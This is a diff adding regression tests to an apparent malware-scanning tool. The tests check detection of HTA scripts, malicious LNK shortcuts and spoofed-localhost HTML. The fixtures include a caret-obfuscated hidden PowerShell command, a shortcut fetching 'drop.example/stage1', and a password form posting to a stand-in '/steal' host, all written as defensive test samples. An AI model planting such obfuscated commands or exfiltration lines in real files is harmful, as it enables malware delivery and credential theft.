@@ -421,10 +421,17 @@ def test_lnk_padding_evasion_and_caret_deobf_and_benign_viewers(tmp_path: Path) 
 def test_hta_executable_rule_fires_on_active_hta_and_skips_plain_text(
     tmp_path: Path,
 ) -> None:
-    hta_app = b"<HTA:APPLICATION ID='x' SHOWINTASKBAR='no'/><script>var x=1;</script>"
-    res = _scan(tmp_path, "payload.hta", hta_app)
-    assert "HTML_HTA_EXECUTABLE" in _rule_ids(res)
-    assert res.risk_level >= RiskLevel.YELLOW
+    # Branch 1: <HTA:APPLICATION> tag even without <script> or .hta extension
+    hta_decl_html = b"<html><head><HTA:APPLICATION ID='x' SHOWINTASKBAR='no'/></head></html>"
+    res_decl = _scan(tmp_path, "embedded_hta.html", hta_decl_html)
+    assert "HTML_HTA_EXECUTABLE" in _rule_ids(res_decl)
+    assert res_decl.risk_level >= RiskLevel.YELLOW
+
+    # Branch 2: .hta file with active <script> and NO <HTA:APPLICATION> tag
+    hta_script_only = b"<script>var x = 1;</script>"
+    res_scr = _scan(tmp_path, "script_only.hta", hta_script_only)
+    assert "HTML_HTA_EXECUTABLE" in _rule_ids(res_scr)
+    assert res_scr.risk_level >= RiskLevel.YELLOW
 
     # Plain text .hta (like corpus_v2/benign_script_6_0.hta) stays GREEN 0
     plain_hta = b"echo 'hello 6/0'\nprint('normal document text')\nGet-Date\n"
@@ -618,6 +625,131 @@ def test_pe_strings_suspicious_three_state_calibration(
     data = _minimal_pe(payload)
     ctx = AnalysisContext(
         path=Path("probe.exe"),
+        data=data,
+        size=len(data),
+        detected_type="pe",
+    )
+    inds = PePipeline().analyze(ctx)
+    hit = next(i for i in inds if i.rule_id == "PE_STRINGS_SUSPICIOUS")
+    assert hit.weight == expected_weight
+    assert hit.severity == expected_sev
+
+
+# ---------------------------------------------------------------------------
+# Pre-Merge Review r1 Regression Tests (Majors #2-#4 & Nits #5-#7)
+# ---------------------------------------------------------------------------
+
+
+def test_lnk_extra_data_capped_and_caret_deobf_and_remote_url_and_json_viewer(
+    tmp_path: Path,
+) -> None:
+    # Major #2: >512 dummy ExtraData blocks before %comspec% must escalate to HIGH 30.
+    dummy_blk = struct.pack("<II", 8, 0xA0000099)
+    env_blk = _make_env_extra_block(r"%comspec%")
+    capped_lnk = _build_lnk(
+        arguments="/x benign_flag",
+        extra_blocks=[dummy_blk] * 513 + [env_blk],
+    )
+    info = parse_lnk(capped_lnk)
+    assert info.extra_data_capped is True
+    res_cap = _scan(tmp_path, "capped_extra.lnk", capped_lnk)
+    arg_cap = next(i for i in res_cap.all_indicators() if i.rule_id == "LNK_ARGUMENTS")
+    assert arg_cap.weight == 30
+    assert arg_cap.severity == Severity.HIGH
+
+    # Nit #7: Caret-obfuscated LNK arguments uncover hidden command -> GEN_SCRIPT_DEOBFUSCATED
+    caret_lnk = _build_lnk(
+        relative_path="helper.exe",
+        arguments="c^m^d /c p^o^w^e^r^s^h^e^l^l -nop -w hidden",
+    )
+    res_caret = _scan(tmp_path, "caret.lnk", caret_lnk)
+    ids_caret = _rule_ids(res_caret)
+    assert "GEN_SCRIPT_DEOBFUSCATED" in ids_caret
+    assert "LNK_ARGUMENTS" in ids_caret
+    assert res_caret.risk_level == RiskLevel.RED
+
+    # Nit #7: Non-viewer executable with remote URL/UNC argument -> HIGH 30
+    remote_lnk = _build_lnk(
+        relative_path="custom_loader.exe",
+        arguments="https://drop.example/stage1",
+    )
+    res_rem = _scan(tmp_path, "remote.lnk", remote_lnk)
+    arg_rem = next(i for i in res_rem.all_indicators() if i.rule_id == "LNK_ARGUMENTS")
+    assert arg_rem.weight == 30
+
+    # Nit #5 & #6: Chrome shortcut opening a .json URL (+ drive-only IDList item) stays GREEN 15
+    drive_only = struct.pack("<H", 7) + b"\x2fC:\\\x00"
+    chrome_json = _build_lnk(
+        idlist_items=[drive_only],
+        link_info=_make_link_info(
+            local_base_path=r"C:\Program Files\Google\Chrome\chrome.exe"
+        ),
+        arguments="--app=https://intranet.example.org/api/data.json",
+    )
+    res_cj = _scan(tmp_path, "chrome_json.lnk", chrome_json)
+    assert res_cj.risk_level == RiskLevel.GREEN
+    assert res_cj.score == 15
+
+
+def test_lnk_read_cstr_ansi_bounds_missing_nul_in_large_linkinfo() -> None:
+    # Major #3: Missing NUL byte in a large LinkInfo must stay bounded to 512 chars.
+    big_payload = b"A" * 100_000
+    hdr_size = 0x1C
+    total = hdr_size + len(big_payload)
+    li = struct.pack("<IIIIIII", total, hdr_size, 0x01, 0, hdr_size, 0, 0) + big_payload
+    info = parse_lnk(_build_lnk(link_info=li))
+    assert len(info.local_base_path) == 512
+
+
+def test_web_localhost_subdomain_bypass_is_blocked(tmp_path: Path) -> None:
+    # Major #4: localhost.evil.example and 127.0.0.1.nip.io are NOT local hosts!
+    js_spoof = (
+        b"<!DOCTYPE html><html><body>"
+        b'<script>window.location.href = "https://localhost.evil.example/login";</script>'
+        b"</body></html>"
+    )
+    res_js = _scan(tmp_path, "spoof_js.html", js_spoof)
+    assert "HTML_EXTERNAL_REDIRECT" in _rule_ids(res_js)
+
+    meta_spoof = (
+        b"<!DOCTYPE html><html><head>"
+        b'<meta http-equiv="refresh" content="0;url=http://127.0.0.1.nip.io/auth">'
+        b"</head><body><script>var a=1;</script></body></html>"
+    )
+    res_meta = _scan(tmp_path, "spoof_meta.html", meta_spoof)
+    assert "HTML_EXTERNAL_REDIRECT" in _rule_ids(res_meta)
+
+    exfil_spoof = (
+        b'<!DOCTYPE html><html><body><input type="password">'
+        b'<script>const u = "https://localhost-auth.example/steal"; fetch(u);</script>'
+        b"</body></html>"
+    )
+    res_exfil = _scan(tmp_path, "spoof_exfil.html", exfil_spoof)
+    assert "HTML_CREDENTIAL_FORM" in _rule_ids(res_exfil)
+
+
+@pytest.mark.parametrize(
+    ("auth_status", "expected_weight", "expected_sev"),
+    [
+        ("Valid", 0, Severity.INFO),
+        ("NotSigned", 15, Severity.MEDIUM),
+        (None, 20, Severity.MEDIUM),
+    ],
+)
+def test_pe_strings_three_generic_tokens_branch(
+    monkeypatch,
+    auth_status: str | None,
+    expected_weight: int,
+    expected_sev: Severity,
+) -> None:
+    # Nit #7: Explicitly test len(tokens) >= 3 with 0 PE_HIGH_SIGNAL_TOKENS.
+    import malaz.pipelines.pe_pipeline as pe_mod
+
+    monkeypatch.setattr(pe_mod, "authenticode_status", lambda _ctx: auth_status)
+    monkeypatch.setattr(pe_mod, "_signature_facts", lambda _ctx: None)
+    data = _minimal_pe(b"cmd.exe certutil schtasks")
+    ctx = AnalysisContext(
+        path=Path("three_generic.exe"),
         data=data,
         size=len(data),
         detected_type="pe",
